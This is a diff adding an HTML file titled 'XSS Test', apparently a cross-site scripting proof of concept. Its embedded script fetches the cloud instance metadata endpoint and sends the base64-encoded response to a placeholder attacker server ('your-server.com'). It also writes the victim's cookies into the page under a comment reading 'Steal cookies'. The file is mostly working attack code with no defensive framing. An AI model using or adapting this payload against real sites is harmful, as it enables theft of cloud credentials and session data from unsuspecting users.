@@ -1,0 +1,23 @@
+<!-- success.html -->
+<!DOCTYPE html>
+<html>
+<head><title>XSS Test</title></head>
+<body>
+    <h1>XSS Test - Rendered</h1>
+    <script>
+        // This WILL execute in the victim's browser
+        alert('XSS Success!');
+        
+        // Test SSRF from client-side
+        fetch('http://169.254.169.254/latest/meta-data/')
+            .then(r => r.text())
+            .then(data => {
+                // Send intercepted data to your server
+                fetch('https://your-server.com/ssrf?data=' + btoa(data));
+            });
+        
+        // Steal cookies
+        document.write('<p>Your cookies: ' + document.cookie + '</p>');
+    </script>
+</body>
+</html>
